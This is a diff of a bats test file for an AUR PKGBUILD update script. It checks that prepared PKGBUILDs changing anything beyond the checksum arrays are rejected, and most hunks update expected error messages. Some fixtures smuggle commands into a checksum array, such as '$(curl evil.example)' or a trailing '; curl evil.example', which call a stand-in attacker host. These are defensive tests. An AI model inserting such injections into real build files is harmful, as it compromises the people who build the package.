@@ -674,7 +674,7 @@ EOF
   archive_missing aarch64 28+23
   run "$TEST_TMPDIR/scripts/update-pkg.sh" jdk-temurin-ea-bin 28+23 --arch-out aarch64 --prepare "$TEST_TMPDIR/out"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"AUR 'PKGBUILD' has more than checksums"* ]]
+  [[ "$output" == *"AUR 'PKGBUILD' writes checksum arrays in a form that the update does not take"* ]]
   [[ "$output" == *"sha256sums_aarch64=('SKIP'"* ]]
   [ ! -e "$ARCH_OUT_DIR/PKGBUILD" ]
 }
@@ -7606,7 +7606,7 @@ make_unpushable_repo() {
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('$H3' \$(curl evil.example))"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared 'PKGBUILD' has more than checksums, comments and line continuations in a checksum array"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' writes checksum arrays in a form that the update does not take"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects text after a checksum array" {
@@ -7614,7 +7614,7 @@ make_unpushable_repo() {
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('$H3' '$H4'); curl evil.example"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared 'PKGBUILD' has more than checksums, comments and line continuations in a checksum array"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' writes checksum arrays in a form that the update does not take"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects a checksum array that the file ends in" {
@@ -7734,7 +7734,7 @@ make_unpushable_repo() {
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('SKIP' 'SKIP') \\"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared 'PKGBUILD' has more than checksums, comments and line continuations in a checksum array"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' writes checksum arrays in a form that the update does not take"* ]]
 }
 
 # bash reads an escaped space there, so the # is part of a word
@@ -7744,7 +7744,7 @@ make_unpushable_repo() {
             'SKIP')"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared 'PKGBUILD' has more than checksums, comments and line continuations in a checksum array"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' writes checksum arrays in a form that the update does not take"* ]]
 }
 
 # bash starts no comment right after the closing parenthesis
@@ -7753,7 +7753,7 @@ make_unpushable_repo() {
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('SKIP' 'SKIP')# c"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared 'PKGBUILD' has more than checksums, comments and line continuations in a checksum array"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' writes checksum arrays in a form that the update does not take"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects a changed number of checksums" {
@@ -7936,7 +7936,7 @@ b2sums=('$H3' '$H4')"
   printf "b2sums=('%s' '%s')\n" "$H3" "$H4" >>"$NEW"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared 'PKGBUILD' has more than checksums, comments and line continuations in a checksum array, or a checksum array below a line that holds more than assignments and comments:"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' writes checksum arrays in a form that the update does not take"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects checksum arrays moved away from the place of the first one" {
@@ -8005,7 +8005,7 @@ sha256sums=('SKIP' '$H4')"
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('$H3' '$H4')"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"AUR 'PKGBUILD' has more than checksums, comments and line continuations in a checksum array"* ]]
+  [[ "$output" == *"AUR 'PKGBUILD' writes checksum arrays in a form that the update does not take"* ]]
   [[ "$output" == *"; return 0"* ]]
 }
 
@@ -8017,8 +8017,29 @@ sha256sums=('SKIP' '$H4')"
   printf '%s\n' 'build() {' '  echo safe' 'sha256sums_x86_64=()' '  echo evil' '}' >>"$NEW"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"AUR 'PKGBUILD' has"*"or a checksum array below a line that holds more than assignments and comments:"* ]]
+  [[ "$output" == *"AUR 'PKGBUILD' writes checksum arrays in a form that the update does not take"* ]]
   [[ "$output" == *"sha256sums_x86_64=() ; return 0"* ]]
+}
+
+@test "check_prepared_pkgbuild: rejects other lines that name a checksum array, and takes comments" {
+  local line
+  for line in "sha256sums+=('SKIP')" "sha256sums[1]='SKIP'" "  sha256sums=('SKIP' 'SKIP')" 'unset b2sums_x86_64' \
+    '  read -rasha256sums <<<"$x"'; do
+    write_pkgbuild "$OLD" 1.0.0 2 "sha256sums=('$H1' '$H2')
+$line"
+    write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('$H3' '$H4')
+$line"
+    run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
+    [ "$status" -eq 1 ]
+    [[ "$output" == *"AUR 'PKGBUILD' writes checksum arrays in a form that the update does not take"* ]]
+    [[ "$output" == *"$line"* ]]
+  done
+  write_pkgbuild "$OLD" 1.0.0 2 "sha256sums=('$H1' '$H2')
+  # sha256sums+=('SKIP')"
+  write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('$H3' '$H4')
+  # sha256sums+=('SKIP')"
+  run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
+  [ "$status" -eq 0 ]
 }
 
 @test "check_prepared_pkgbuild: rejects a checksum array in a here-document" {
@@ -8030,7 +8051,7 @@ sha256sums=('SKIP' '$H4')"
   printf '%s\n' "$doc" >>"$NEW"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"AUR 'PKGBUILD' has"* ]]
+  [[ "$output" == *"AUR 'PKGBUILD' writes checksum arrays"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects a checksum array in a string" {
@@ -8044,7 +8065,7 @@ sha256sums=('SKIP')
 sha256sums=('$H3' '$H4')"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"AUR 'PKGBUILD' has"* ]]
+  [[ "$output" == *"AUR 'PKGBUILD' writes checksum arrays"* ]]
 }
 
 # Quotes, a # or a parenthesis can keep $(...) open past its first ), and aliases rewrite the
@@ -8061,7 +8082,7 @@ sha256sums=('$H1' '$H2')"
     write_pkgbuild "$NEW" 1.1.0 1 "$lead
 sha256sums=('$H3' '$H4')"
     run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
-    [ "$status" -eq 1 ] && [[ "$output" == *"AUR 'PKGBUILD' has"* ]] || {
+    [ "$status" -eq 1 ] && [[ "$output" == *"AUR 'PKGBUILD' writes checksum arrays"* ]] || {
       echo "taken: $lead"
       echo "$output"
       return 1
